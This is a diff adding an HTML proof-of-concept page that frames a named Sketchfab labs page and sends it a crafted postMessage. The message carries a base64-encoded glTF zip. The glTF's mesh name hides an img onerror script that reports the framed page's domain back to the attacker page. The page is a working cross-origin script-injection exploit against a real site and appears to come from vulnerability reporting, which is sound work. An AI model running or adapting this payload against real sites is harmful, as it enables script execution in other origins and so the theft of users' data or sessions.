@@ -1,0 +1,15 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>5258 cross-origin delivery PoC</title>
+<h3>5258 PoC: frames labs.sketchfab.com/experiments/download-api/?log=html and posts the SketchfabImporter message</h3>
+<iframe id="f" src="https://labs.sketchfab.com/experiments/download-api/?log=html" width="100%" height="600"></iframe>
+<script>
+window.addEventListener('message', function(e){ if (typeof e.data === 'string' && e.data.indexOf('pwn5258:') === 0) document.title = 'GOT|' + e.data; });
+var f = document.getElementById('f');
+f.addEventListener('load', function(){
+  setTimeout(function(){
+    f.contentWindow.postMessage({source:'sketchfab-importer', download:{gltf:{url:"data:application/zip;base64,UEsDBBQAAAAAAJRiml02EhyOlAMAAJQDAAAGAAAAYS5nbHRmeyJhc3NldCI6IHsidmVyc2lvbiI6ICIyLjAifSwgImJ1ZmZlcnMiOiBbeyJ1cmkiOiAiZGF0YS5iaW4iLCAiYnl0ZUxlbmd0aCI6IDEwMn1dLCAiYnVmZmVyVmlld3MiOiBbeyJidWZmZXIiOiAwLCAiYnl0ZU9mZnNldCI6IDAsICJieXRlTGVuZ3RoIjogMzZ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogMzYsICJieXRlTGVuZ3RoIjogMTJ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogNDgsICJieXRlTGVuZ3RoIjogNDh9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogOTYsICJieXRlTGVuZ3RoIjogNn1dLCAiYWNjZXNzb3JzIjogW3siYnVmZmVyVmlldyI6IDAsICJjb21wb25lbnRUeXBlIjogNTEyNiwgImNvdW50IjogMywgInR5cGUiOiAiVkVDMyJ9LCB7ImJ1ZmZlclZpZXciOiAxLCAiY29tcG9uZW50VHlwZSI6IDUxMjEsICJjb3VudCI6IDMsICJ0eXBlIjogIlZFQzQifSwgeyJidWZmZXJWaWV3IjogMiwgImNvbXBvbmVudFR5cGUiOiA1MTI2LCAiY291bnQiOiAzLCAidHlwZSI6ICJWRUM0In0sIHsiYnVmZmVyVmlldyI6IDMsICJjb21wb25lbnRUeXBlIjogNTEyMywgImNvdW50IjogMywgInR5cGUiOiAiU0NBTEFSIn1dLCAibWF0ZXJpYWxzIjogW3sicGJyTWV0YWxsaWNSb3VnaG5lc3MiOiB7fX1dLCAibWVzaGVzIjogW3sibmFtZSI6ICI8aW1nIHNyYz14IG9uZXJyb3I9XCJwYXJlbnQucG9zdE1lc3NhZ2UoJ3B3bjUyNTg6Jytkb2N1bWVudC5kb21haW4sJyonKVwiPiIsICJwcmltaXRpdmVzIjogW3siYXR0cmlidXRlcyI6IHsiUE9TSVRJT04iOiAwLCAiSk9JTlRTXzAiOiAxLCAiV0VJR0hUU18wIjogMn0sICJpbmRpY2VzIjogMywgIm1hdGVyaWFsIjogMH1dfV0sICJub2RlcyI6IFt7Im1lc2giOiAwfV0sICJzY2VuZXMiOiBbeyJub2RlcyI6IFswXX1dLCAic2NlbmUiOiAwfVBLAwQUAAAAAACUYppdXH5gPGYAAABmAAAACAAAAGRhdGEuYmluAAAAAAAAAAAAAAAAAACAPwAAAAAAAAAAAAAAAAAAgD8AAAAAAAAAAAAAAAAAAAAAAACAPwAAAAAAAAAAAAAAAAAAgD8AAAAAAAAAAAAAAAAAAIA/AAAAAAAAAAAAAAAAAAABAAIAUEsBAhQDFAAAAAAAlGKaXTYSHI6UAwAAlAMAAAYAAAAAAAAAAAAAAIABAAAAAGEuZ2x0ZlBLAQIUAxQAAAAAAJRiml1cfmA8ZgAAAGYAAAAIAAAAAAAAAAAAAACAAbgDAABkYXRhLmJpblBLBQYAAAAAAgACAGoAAABEBAAAAAA="}}}, '*');
+  }, 1500);
+});
+</script>
